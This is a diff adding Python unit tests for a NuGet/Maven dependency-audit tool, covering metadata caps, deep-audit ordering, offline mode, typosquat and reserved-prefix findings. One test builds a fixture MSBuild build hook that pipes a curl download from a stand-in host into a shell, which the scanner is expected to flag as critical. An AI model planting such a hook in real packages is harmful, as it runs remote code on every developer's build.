@@ -324,6 +324,130 @@ class NugetMavenOsvTests(unittest.TestCase):
                       data["coverage"]["notes"])
         self.assertFalse([c for c in http.calls if c[0] == "POST" and "Contoso" in c[2]])
 
+class NugetMavenAuditFlowTests(unittest.TestCase):
+    REG = "https://api.nuget.org/v3/registration5-gz-semver2/"
+    FLAT = "https://api.nuget.org/v3-flatcontainer/"
+    SEARCH = "https://azuresearch-usnc.nuget.org/query"
+
+    def setUp(self):
+        self.tmp = tempfile.TemporaryDirectory()
+        self.root = Path(self.tmp.name) / "repo"
+        self.scratch = Path(self.tmp.name) / "scratch"
+
+    def tearDown(self):
+        self.tmp.cleanup()
+
+    def write(self, files):
+        for rel, content in files.items():
+            p = self.root / rel
+            p.parent.mkdir(parents=True, exist_ok=True)
+            p.write_text(content)
+
+    def http(self, old=(), young=(), verified=(), downloads=None):
+        from tests.test_audit_nuget import UrlHttp, iso, registration
+
+        class FlowHttp(UrlHttp):
+            def post_json(self, url, body, timeout=30):
+                self.calls.append(("POST", url))
+                return {"results": [{} for _ in body["queries"]]}
+
+        docs = {}
+        for pid in old:
+            docs[self.REG + pid.lower() + "/"] = registration(pid, [f"{i}.0.0" for i in range(1, 11)], iso(3000))
+        for pid in young:
+            docs[self.REG + pid.lower() + "/"] = registration(pid, ["1.0.0"], iso(2))
+        docs[self.SEARCH] = {"data": [{"id": v, "verified": True} for v in verified]}
+        return FlowHttp(docs, downloads or {})
+
+    def run_deps(self, http, **kw):
+        return check_deps.run(self.root, self.scratch, offline=kw.get("offline", False), max_deep=kw.get("max_deep", 25),
+                              max_bytes=5_000_000, runner=FakeRunner(npm=False), http=http,
+                              max_meta=kw.get("max_meta", 300))
+
+    def csproj(self, refs):
+        return "<Project><ItemGroup>" + "".join(
+            f'<PackageReference Include="{n}" Version="{v}" />' for n, v in refs) + "</ItemGroup></Project>"
+
+    def nupkg_url(self, pid, ver):
+        return f"{self.FLAT}{pid.lower()}/{ver}/{pid.lower()}.{ver}.nupkg"
+
+    def test_max_meta_cap(self):
+        deps_ = ",".join(f'"Pkg.N{i}": {{"type": "Transitive", "resolved": "1.0.0"}}' for i in range(1000))
+        self.write({"A/packages.lock.json": '{"version": 1, "dependencies": {"net8.0": {' + deps_ + "}}}"})
+        http = self.http()
+        data = self.run_deps(http, max_meta=10, max_deep=0)
+        reg_gets = [c for c in http.calls if c[0] == "GET" and c[1].startswith(self.REG)]
+        self.assertEqual(len(reg_gets), 10)
+        self.assertEqual(len([x for x in data["coverage"]["not_audited"] if x["reason"] == "max-meta"]), 990)
+
+    def test_direct_dependency_deep_audited_without_flags(self):
+        from tests.test_audit_nuget import nupkg
+        self.write({"A/A.csproj": self.csproj([("Serilog", "10.0.0")])})
+        http = self.http(old=["Serilog"], verified=["Serilog"],
+                         downloads={self.nupkg_url("Serilog", "10.0.0"): nupkg({"lib/net8.0/Serilog.dll": b"MZ"})})
+        data = self.run_deps(http)
+        self.assertEqual([c[1] for c in http.calls if c[0] == "DOWNLOAD"], [self.nupkg_url("Serilog", "10.0.0")])
+        self.assertEqual([d["name"] for d in data["deep_audits"]], ["Serilog"])
+        self.assertFalse([f for f in data["findings"] if f["severity"] in ("HIGH", "CRITICAL")])
+
+    def test_transitive_unflagged_not_downloaded(self):
+        self.write({"A/packages.lock.json": '{"version": 1, "dependencies": {"net8.0": {"Old.Lib": '
+                                            '{"type": "Transitive", "resolved": "10.0.0"}}}}'})
+        http = self.http(old=["Old.Lib"])
+        self.run_deps(http)
+        self.assertFalse([c for c in http.calls if c[0] == "DOWNLOAD"])
+
+    def test_priority_order(self):
+        self.write({"A/A.csproj": self.csproj([("Newtonsoft.Jsom", "1.0.0"), ("Young.Lib", "1.0.0"),
+                                                ("Serilog", "10.0.0")])})
+        http = self.http(old=["Newtonsoft.Jsom", "Serilog"], young=["Young.Lib"])
+        data = self.run_deps(http, max_deep=1)
+        self.assertEqual([d["name"] for d in data["deep_audits"]], ["Newtonsoft.Jsom"])
+        skipped = {x["name"] for x in data["coverage"]["not_audited"] if x["reason"] == "max-deep"}
+        self.assertEqual(skipped, {"Young.Lib", "Serilog"})
+
+    def test_build_hook_finding_raised_by_scan(self):
+        from tests.fixture_factory import CURL, HOST, J, PIPE, SH
+        from tests.test_audit_nuget import nupkg
+        targets = J('<Project><Target Name="X" BeforeTargets="Build"><Exec Command="', CURL, " -s https://", HOST,
+                    "/n", PIPE, SH, '" /></Target></Project>')
+        self.write({"A/A.csproj": self.csproj([("Contoso.Helpers", "10.0.0")])})
+        http = self.http(old=["Contoso.Helpers"], downloads={self.nupkg_url("Contoso.Helpers", "10.0.0"): nupkg(
+            {"build/Contoso.Helpers.targets": targets})})
+        data = self.run_deps(http)
+        hook = [f for f in data["findings"] if f["rule_id"] == "DEP-BUILD-HOOK"]
+        self.assertEqual(hook[0]["severity"], "CRITICAL")
+
+    def test_build_targets_alone_stay_medium(self):
+        from tests.test_audit_nuget import nupkg
+        self.write({"A/A.csproj": self.csproj([("Good.Tool", "10.0.0")])})
+        http = self.http(old=["Good.Tool"], downloads={self.nupkg_url("Good.Tool", "10.0.0"): nupkg(
+            {"build/Good.Tool.targets": "<Project><PropertyGroup><X>1</X></PropertyGroup></Project>",
+             "analyzers/dotnet/cs/Good.dll": b"MZ"})})
+        data = self.run_deps(http)
+        self.assertEqual([f["severity"] for f in data["findings"] if f["rule_id"] == "DEP-BUILD-HOOK"], ["MEDIUM"])
+        self.assertFalse([f for f in data["findings"] if f["rule_id"] == "DEP-DEEP-RED-FLAGS"])
+
+    def test_unverified_reserved_prefix_high(self):
+        self.write({"A/A.csproj": self.csproj([("Microsoft.Extensions.Fancy", "1.0.0")])})
+        http = self.http(young=["Microsoft.Extensions.Fancy"])
+        data = self.run_deps(http, max_deep=0)
+        f = [f for f in data["findings"] if "reserved prefix" in f["title"]]
+        self.assertEqual(f[0]["severity"], "HIGH")
+
+    def test_verified_reserved_prefix_drops_typosquat(self):
+        self.write({"A/A.csproj": self.csproj([("Microsoft.Extensions.Optionz", "10.0.0")])})
+        http = self.http(old=["Microsoft.Extensions.Optionz"], verified=["Microsoft.Extensions.Optionz"])
+        data = self.run_deps(http, max_deep=0)
+        self.assertFalse([f for f in data["findings"] if f["rule_id"] == "DEP-TYPOSQUAT"])
+
+    def test_offline_no_nuget_maven_requests(self):
+        self.write({"A/A.csproj": self.csproj([("Serilog", "10.0.0")]),
+                    "build.gradle.kts": 'dependencies { implementation("org.slf4j:slf4j-api:2.0.13") }\n'})
+        http = self.http()
+        self.run_deps(http, offline=True)
+        self.assertEqual(http.calls, [])
+
 
 @unittest.skipUnless(os.environ.get("CSR_LIVE") == "1", "set CSR_LIVE=1 for live network smoke test")
 class LiveSmoke(unittest.TestCase):
